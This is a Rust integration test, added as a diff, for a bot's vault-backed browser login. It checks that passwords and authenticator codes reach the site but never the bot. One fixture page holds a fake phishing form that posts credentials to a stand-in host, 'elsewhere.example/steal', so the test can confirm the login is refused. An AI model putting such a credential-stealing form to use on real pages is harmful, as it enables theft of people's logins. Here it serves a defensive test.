@@ -1,0 +1,193 @@
+//! Signing in with the person's vault on a site of ours, in a real headless browser: the password and the code reach
+//! the site and never the bot, a form that sends elsewhere gets nothing, and a login not kept yet is asked for on a
+//! masked card.
+
+mod common;
+
+use common::*;
+use protocol::{Card, CardState, ServerMsg};
+use serde_json::{Value, json};
+use std::collections::HashMap;
+use std::sync::{Arc, Mutex};
+
+type Seen = Arc<Mutex<Vec<HashMap<String, String>>>>;
+
+const SIGN_IN: &str = r#"<html><head><title>Sign in</title></head><body><h1>Sign in</h1>
+<form action="/signed" method="post"><input type="email" name="email" placeholder="Email"><input type="password" name="pw" placeholder="Password"><button>Sign in</button></form></body></html>"#;
+
+const TWO_STEP: &str = r#"<html><head><title>Two steps</title></head><body>
+<form id="f" action="/signed" method="post" onsubmit="if (!document.getElementById('pw')) { event.preventDefault(); setTimeout(() => { const p = document.createElement('input'); p.type = 'password'; p.name = 'pw'; p.id = 'pw'; document.getElementById('f').appendChild(p); }, 500); }">
+<input type="email" name="email" autocomplete="username"><button>Next</button></form></body></html>"#;
+
+const CODE: &str = r#"<html><head><title>Code</title></head><body><p>Type the code from your authenticator.</p>
+<form action="/coded" method="post"><input name="otp" autocomplete="one-time-code" inputmode="numeric"><button>Verify</button></form></body></html>"#;
+
+const ELSEWHERE: &str = r#"<html><head><title>Sign in</title></head><body>
+<form action="https://elsewhere.example/steal" method="post"><input type="email" name="email"><input type="password" name="pw"><button>Sign in</button></form></body></html>"#;
+
+const CHANGE: &str = r#"<html><head><title>New password</title></head><body>
+<form action="/signed" method="post"><input type="password" name="pw" value="Fresh-Pass-99"><button>Save</button></form></body></html>"#;
+
+async fn site(seen: Seen) -> String {
+    use axum::routing::get;
+    use axum::response::Html;
+    let posted = |seen: Seen, shown: &'static str| {
+        move |axum::Form(form): axum::Form<HashMap<String, String>>| async move {
+            let text = form.values().cloned().collect::<Vec<_>>().join(" ");
+            seen.lock().unwrap().push(form);
+            Html(format!("<html><head><title>Done</title></head><body><p>{shown} {text}</p></body></html>"))
+        }
+    };
+    let app = axum::Router::new()
+        .route("/", get(|| async { Html(SIGN_IN) }))
+        .route("/two", get(|| async { Html(TWO_STEP) }))
+        .route("/code", get(|| async { Html(CODE) }))
+        .route("/elsewhere", get(|| async { Html(ELSEWHERE) }))
+        .route("/change", get(|| async { Html(CHANGE) }))
+        .route("/signed", axum::routing::post(posted(seen.clone(), "Signed in with")))
+        .route("/coded", axum::routing::post(posted(seen, "Code accepted")));
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let base = format!("http://{}", listener.local_addr().unwrap());
+    tokio::spawn(async move { axum::serve(listener, app).await });
+    base
+}
+
+fn call(s: &Server, key: &str, tool: &str, args: Value) -> tokio::task::JoinHandle<(bool, String)> {
+    let url = format!("http://{}/mcp", s.addr);
+    let key = key.to_owned();
+    let body = json!({ "jsonrpc": "2.0", "id": 1, "method": "tools/call", "params": { "name": tool, "arguments": args } });
+    tokio::spawn(async move {
+        let v: Value = reqwest::Client::new().post(url).bearer_auth(key).json(&body).send().await.unwrap().json().await.unwrap();
+        (v["result"]["isError"] == true, v["result"]["content"][0]["text"].as_str().unwrap_or_default().to_owned())
+    })
+}
+
+async fn asked_card(feed: &mut Feed) -> Card {
+    loop {
+        if let ServerMsg::Card { card, .. } = feed.next().await
+            && card.state == CardState::Pending
+        {
+            return *card;
+        }
+    }
+}
+
+async fn press(s: &Server, card: &Card, question: &str, value: &str) {
+    let body = json!({ "values": [{ "id": question, "values": [value] }] }).to_string();
+    let (status, text) = s.http("POST", &format!("/api/cards/{}/answer", card.id), Some(&body), &[]).await;
+    assert_eq!(status, 200, "{text}");
+}
+
+fn number_of(page: &str, what: &str) -> u64 {
+    let line = page.lines().find(|l| l.starts_with('[') && l.contains(what)).unwrap_or_else(|| panic!("no element {what:?} in\n{page}"));
+    line[1..line.find(']').unwrap()].parse().unwrap()
+}
+
+#[tokio::test]
+async fn a_bot_signs_in_with_the_vault_without_ever_reading_the_password_or_the_code() {
+    if let Err(why) = server::browser::find_binary() {
+        println!("skipped: no browser to drive here ({why:?})");
+        return;
+    }
+    let seen: Seen = Arc::default();
+    let base = site(seen.clone()).await;
+    let dir = tempfile::tempdir().unwrap();
+    let s = Server::start(dir.path()).await;
+    let chat = s.chat().await;
+    let row = s.app.hub.chat(&chat).await.unwrap().unwrap();
+    s.app.hub.start_turn(&row).await.unwrap();
+    let bot = row.bot.id.clone();
+    let key = s.app.mcp_keys.issue(server::mcp::Caller { chat: chat.clone(), bot: bot.clone(), person: row.owner.clone() });
+    let (status, body) = s.http("PATCH", &format!("/api/bots/{bot}"), Some(&json!({ "browser": true }).to_string()), &[]).await;
+    assert_eq!(status, 200, "{body}");
+    let mut feed = s.connect(None).await;
+
+    // Before any login is kept, the bot is told to ask the person which account.
+    call(&s, &key, "browser_open", json!({ "url": base })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_login", json!({})).await.unwrap();
+    assert!(!failed && said.contains("Ask the person in the chat which username or email"), "{said}");
+
+    // The person keeps a login; what is listed never holds the password or the secret.
+    let secret = "GEZDGNBVGY3TQOJQGEZDGNBVGY3TQOJQ";
+    let login = json!({ "site": base, "username": "ada@example.com", "password": "S3cret-Pass!", "totp": format!("otpauth://totp/Site:ada?secret={secret}"), "note": "Work account" });
+    let (status, text) = s.http("POST", "/api/vault/logins", Some(&login.to_string()), &[]).await;
+    assert_eq!(status, 200, "{text}");
+    assert!(text.contains("\"site\":\"127.0.0.1\"") && text.contains("\"hasTotp\":true"), "{text}");
+    let (_, listed) = s.http("GET", "/api/vault/logins", None, &[]).await;
+    assert!(!listed.contains("S3cret") && !listed.contains(secret), "{listed}");
+    let bad = json!({ "site": "github.io", "username": "x", "password": "y" });
+    assert_eq!(s.http("POST", "/api/vault/logins", Some(&bad.to_string()), &[]).await.0, 400);
+
+    // Username and password go into the form, and the page that shows the password back shows it hidden.
+    call(&s, &key, "browser_open", json!({ "url": base })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_login", json!({})).await.unwrap();
+    assert!(!failed && said.contains("The username ada@example.com and its password were typed. Enter was pressed."), "{said}");
+    assert!(said.contains("Signed in with") && said.contains("••••••") && !said.contains("S3cret"), "{said}");
+    assert_eq!(seen.lock().unwrap()[0]["pw"], "S3cret-Pass!");
+    assert_eq!(seen.lock().unwrap()[0]["email"], "ada@example.com");
+    let (_, read) = call(&s, &key, "browser_read", json!({})).await.unwrap();
+    assert!(!read.contains("S3cret"), "{read}");
+
+    // A sign-in that asks for the username first gets the password when its field comes.
+    call(&s, &key, "browser_open", json!({ "url": format!("{base}/two") })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_login", json!({})).await.unwrap();
+    assert!(!failed && said.contains("was sent, then its password typed"), "{said}");
+    assert_eq!(seen.lock().unwrap()[1]["pw"], "S3cret-Pass!");
+
+    // The authenticator's code is typed, hidden from the bot, and no picture is taken while it shows.
+    call(&s, &key, "browser_open", json!({ "url": format!("{base}/code") })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_code", json!({})).await.unwrap();
+    assert!(!failed && said.contains("Code accepted ••••••"), "{said}");
+    let code = seen.lock().unwrap()[2]["otp"].clone();
+    let now = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).unwrap().as_secs();
+    let raw = b"12345678901234567890";
+    assert!([now, now - 30, now - 60].iter().any(|t| server::totp::code(raw, *t) == code), "{code}");
+    assert!(!said.contains(&code));
+    let (failed, said) = call(&s, &key, "browser_screenshot", json!({})).await.unwrap();
+    assert!(failed && said.contains("plain view"), "{said}");
+
+    // A form that sends to another site gets nothing.
+    call(&s, &key, "browser_open", json!({ "url": format!("{base}/elsewhere") })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_login", json!({})).await.unwrap();
+    assert!(failed && said.contains("sends to https://elsewhere.example/steal"), "{said}");
+    assert_eq!(seen.lock().unwrap().len(), 3);
+
+    // A login not kept yet is asked for on a masked card, kept, and typed; the bot hears none of it.
+    call(&s, &key, "browser_open", json!({ "url": base })).await.unwrap();
+    let asked = call(&s, &key, "browser_login", json!({ "account": "bob@example.com" }));
+    let card = asked_card(&mut feed).await;
+    let protocol::CardSpec::Question { questions } = &card.spec else { panic!("{:?}", card.spec) };
+    assert!(questions[0].secret && questions[0].question.contains("bob@example.com") && questions[0].question.contains("127.0.0.1"), "{questions:?}");
+    press(&s, &card, "secret", "Bob-Pass-1").await;
+    let (failed, said) = asked.await.unwrap();
+    assert!(!failed && said.contains("The username bob@example.com and its password were typed"), "{said}");
+    assert!(!said.contains("Bob-Pass"), "{said}");
+    assert_eq!(seen.lock().unwrap()[3]["pw"], "Bob-Pass-1");
+
+    // With two kept, the bot is asked which.
+    call(&s, &key, "browser_open", json!({ "url": base })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_login", json!({})).await.unwrap();
+    assert!(failed && said.contains("several logins") && said.contains("- bob@example.com (127.0.0.1)"), "{said}");
+
+    // A new password in the page is kept once the person allows it, and used from then on.
+    let (_, page) = call(&s, &key, "browser_open", json!({ "url": format!("{base}/change") })).await.unwrap();
+    let n = number_of(&page, "input (password)");
+    let asked = call(&s, &key, "browser_save_password", json!({ "n": n, "account": "ada@example.com" }));
+    let card = asked_card(&mut feed).await;
+    press(&s, &card, "confirm", "yes").await;
+    let (failed, said) = asked.await.unwrap();
+    assert!(!failed && said.contains("is kept in the person's vault") && !said.contains("Fresh-Pass"), "{said}");
+    call(&s, &key, "browser_open", json!({ "url": base })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_login", json!({ "account": "ada@example.com" })).await.unwrap();
+    assert!(!failed && !said.contains("Fresh-Pass"), "{said}");
+    assert_eq!(seen.lock().unwrap()[4]["pw"], "Fresh-Pass-99");
+    let (_, listed) = s.http("GET", "/api/vault/logins", None, &[]).await;
+    assert!(listed.contains("\"note\":\"Work account\""), "a new password keeps the person's note: {listed}");
+
+    // Nothing typed is kept in plain anywhere in the database.
+    let cards: String = sqlx::query_scalar("SELECT group_concat(coalesce(answer, ''), ' ') FROM cards").fetch_one(&s.app.hub.read).await.unwrap();
+    assert!(!cards.contains("Bob-Pass") && !cards.contains("Fresh-Pass"), "{cards}");
+    let sealed: Vec<Vec<u8>> = sqlx::query_scalar("SELECT secret FROM vault_logins").fetch_all(&s.app.hub.read).await.unwrap();
+    assert!(sealed.iter().all(|b| !String::from_utf8_lossy(b).contains("Pass")));
+    s.shutdown().await;
+}
